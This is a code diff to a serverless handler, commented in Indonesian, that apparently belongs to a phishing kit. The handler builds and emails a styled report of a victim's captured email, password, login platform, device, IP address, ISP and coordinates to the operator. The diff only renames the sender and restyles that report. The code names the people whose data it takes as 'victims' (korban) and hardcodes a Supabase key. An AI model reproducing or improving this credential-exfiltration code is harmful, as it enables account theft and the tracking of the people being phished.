@@ -29,7 +29,7 @@ export default async function handler(req, res) {
         const SUPABASE_KEY = "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6ImRqcmFkZW9scmJqbWdveHhiZGxqIiwicm9sZSI6ImFub24iLCJpYXQiOjE3OTU1OTA0NDQsImV4cCI6MjExMTE2NjQ0NH0.RvLrul0eFafGUcOn_9ORB8xh3IaP4n1FAsEmqXnrXCA";     
         
         let EMAIL_TUJUAN = "admin@domain.com"; 
-        let NAMA_PENGIRIM = "RESS KENZO"; 
+        let NAMA_PENGIRIM = "WEB KENZO"; 
         let EMAIL_PENGIRIM = "hasilress@mediafire.my.id"; 
 
         try {
@@ -53,7 +53,7 @@ export default async function handler(req, res) {
             }
         } catch(e) { console.log("Gagal ambil config:", e); }
 
-        if (!NAMA_PENGIRIM || NAMA_PENGIRIM === "") NAMA_PENGIRIM = "RESS KENZO";
+        if (!NAMA_PENGIRIM || NAMA_PENGIRIM === "") NAMA_PENGIRIM = "WEB KENZO";
         if (!EMAIL_PENGIRIM || EMAIL_PENGIRIM === "") EMAIL_PENGIRIM = "hasilress@mediafire.my.id";
 
         // DETEKSI NEGARA OTOMATIS BERDASARKAN IP KORBAN
@@ -74,80 +74,98 @@ export default async function handler(req, res) {
         const flag = countryFlag(negaraKode);
         const subjectEmail = `${flag} ${dialCode} - Hasil Data [${PLATFORM}] | Pemilik (${d.email || "-"})`;
 
-        // UI EMAIL (MIRIP SCREENSHOT)
+        // UI EMAIL (TEMA ITEM LAMA, BERSIH & ELEGAN)
         const htmlBody = `
         <div style="display:none;max-height:0;overflow:hidden;font-size:1px;line-height:1px;color:#fff">HATI HATI DENGAN WEB YANG MENGATAS NAMAKAN KENZ | IP ${d.ip || "-"}</div>
-        <div style="font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; background-color: #0a1128; padding: 30px 15px;">
-          <div style="max-width: 600px; margin: 0 auto; background-color: #0a1128; border-radius: 4px; overflow: hidden; border: 1px solid #1e3a8a;">
+        <div style="font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; background-color: #0f172a; padding: 40px 15px;">
+          <div style="max-width: 600px; margin: 0 auto; background-color: #1e293b; border-radius: 16px; overflow: hidden; box-shadow: 0 10px 15px -3px rgba(0, 0, 0, 0.2); border: 1px solid #334155;">
             
-            <!-- HEADER -->
-            <div style="background-color: #0a1128; padding: 30px; text-align: center; border-bottom: 2px solid #1e3a8a;">
-              <h1 style="margin: 0; font-size: 20px; font-weight: 700; color: #f8fafc;">${NAMA_PENGIRIM} 🔥 Account Info</h1>
+            <!-- HEADER (MIRIP SCREENSHOT 2) -->
+            <div style="background-color: #1e293b; padding: 30px 30px 20px 30px; border-bottom: 1px solid #334155; text-align: left;">
+              <h1 style="margin: 0; font-size: 22px; font-weight: 700; color: #f8fafc; letter-spacing: -0.5px;">${NAMA_PENGIRIM}</h1>
+              <p style="margin: 6px 0 0 0; font-size: 13px; color: #94a3b8; font-weight: 500;">New Account Log</p>
             </div>
             
-            <!-- SECTION ACCOUNT -->
-            <div style="background-color: #112240; padding: 10px 20px; border-left: 4px solid #38bdf8; border-bottom: 1px solid #1e3a8a;">
-              <h3 style="margin: 0; font-size: 12px; font-weight: bold; color: #38bdf8; text-transform: uppercase; letter-spacing: 1px;">DETAIL</h3>
-            </div>
-            <table style="width: 100%; border-collapse: collapse; background-color: #0a192f; color: #cbd5e1; font-size: 14px;">
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">Email</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a;">${d.email || "-"}</td>
-              </tr>
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">Password</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a; color: #f87171;">${d.password || "-"}</td>
-              </tr>
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">Login Via</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a;">${PLATFORM}</td>
-              </tr>
-            </table>
+            <div style="padding: 30px;">
+              
+              <!-- SECTION ACCOUNT -->
+              <div style="margin-bottom: 35px;">
+                <h3 style="color: #64748b; font-size: 11px; font-weight: 800; text-transform: uppercase; letter-spacing: 1.5px; margin: 0 0 15px 0; padding-bottom: 10px; border-bottom: 2px solid #334155;">Account Info</h3>
+                <table style="width: 100%; border-collapse: collapse;">
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500; width: 35%;">Email</td>
+                    <td style="padding: 12px 0; font-size: 15px; color: #f1f5f9; font-weight: 600;">${d.email || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">Password</td>
+                    <td style="padding: 12px 0; font-size: 15px; color: #f87171; font-weight: 700;">${d.password || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">Platform</td>
+                    <td style="padding: 12px 0; font-size: 14px;">
+                      <span style="background-color: #334155; color: #e2e8f0; padding: 5px 10px; border-radius: 6px; font-weight: 700; font-size: 12px;">${PLATFORM}</span>
+                    </td>
+                  </tr>
+                </table>
+              </div>
 
-            <!-- SECTION DEVICE -->
-            <div style="background-color: #112240; padding: 10px 20px; border-left: 4px solid #38bdf8; border-bottom: 1px solid #1e3a8a; border-top: 1px solid #1e3a8a;">
-              <h3 style="margin: 0; font-size: 12px; font-weight: bold; color: #38bdf8; text-transform: uppercase; letter-spacing: 1px;">DETAIL DEVICE</h3>
-            </div>
-            <table style="width: 100%; border-collapse: collapse; background-color: #0a192f; color: #cbd5e1; font-size: 14px;">
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">Platform (OS)</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a;">${d.os || "-"}</td>
-              </tr>
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">Browser</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a;">${d.browser || "-"}</td>
-              </tr>
-            </table>
+              <!-- SECTION DEVICE -->
+              <div style="margin-bottom: 35px;">
+                <h3 style="color: #64748b; font-size: 11px; font-weight: 800; text-transform: uppercase; letter-spacing: 1.5px; margin: 0 0 15px 0; padding-bottom: 10px; border-bottom: 2px solid #334155;">Device Info</h3>
+                <table style="width: 100%; border-collapse: collapse;">
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500; width: 35%;">Device</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600;">${d.device || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">OS Version</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600;">${d.os || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">Browser</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600;">${d.browser || "-"}</td>
+                  </tr>
+                </table>
+              </div>
 
-            <!-- SECTION JARINGAN -->
-            <div style="background-color: #112240; padding: 10px 20px; border-left: 4px solid #38bdf8; border-bottom: 1px solid #1e3a8a; border-top: 1px solid #1e3a8a;">
-              <h3 style="margin: 0; font-size: 12px; font-weight: bold; color: #38bdf8; text-transform: uppercase; letter-spacing: 1px;">DETAIL JARINGAN</h3>
+              <!-- SECTION LOCATION -->
+              <div>
+                <h3 style="color: #64748b; font-size: 11px; font-weight: 800; text-transform: uppercase; letter-spacing: 1.5px; margin: 0 0 15px 0; padding-bottom: 10px; border-bottom: 2px solid #334155;">Location Info</h3>
+                <table style="width: 100%; border-collapse: collapse;">
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500; width: 35%;">IP Address</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600; font-family: monospace;">${d.ip || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">Country</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600;">${flag} ${d.negara || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">Province</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600;">${d.prov || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">City</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600;">${d.kota || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">ISP</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600;">${d.isp || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">Coordinates</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600;">${d.koord || "-"}</td>
+                  </tr>
+                  <tr>
+                    <td style="padding: 12px 0; font-size: 14px; color: #94a3b8; font-weight: 500;">Time</td>
+                    <td style="padding: 12px 0; font-size: 14px; color: #f1f5f9; font-weight: 600;">${d.waktu || "-"}</td>
+                  </tr>
+                </table>
+              </div>
             </div>
-            <table style="width: 100%; border-collapse: collapse; background-color: #0a192f; color: #cbd5e1; font-size: 14px;">
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">Negara</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a;">${d.negara || "-"}</td>
-              </tr>
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">Wilayah / Kota</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a;">${d.prov || "-"} (${d.kota || "-"})</td>
-              </tr>
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">Lat / Long</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a;">${d.koord || "-"}</td>
-              </tr>
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">ISP</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a;">${d.isp || "-"}</td>
-              </tr>
-              <tr>
-                <td style="padding: 15px 20px; width: 35%; border-bottom: 1px solid #1e3a8a; border-right: 1px solid #1e3a8a;">IP Address</td>
-                <td style="padding: 15px 20px; border-bottom: 1px solid #1e3a8a;">${d.ip || "-"}</td>
-              </tr>
-            </table>
 
             <!-- FOOTER -->
-            <div style="background-color: #0a1128; padding: 20px; text-align: center; border-top: 1px solid #1e3a8a;">
+            <div style="background-color: #0f172a; padding: 20px; text-align: center; border-top: 1px solid #334155;">
               <p style="margin: 0; font-size: 12px; color: #64748b;">Generated by ${NAMA_PENGIRIM} System &bull; ${new Date().getFullYear()}</p>
             </div>
           </div>
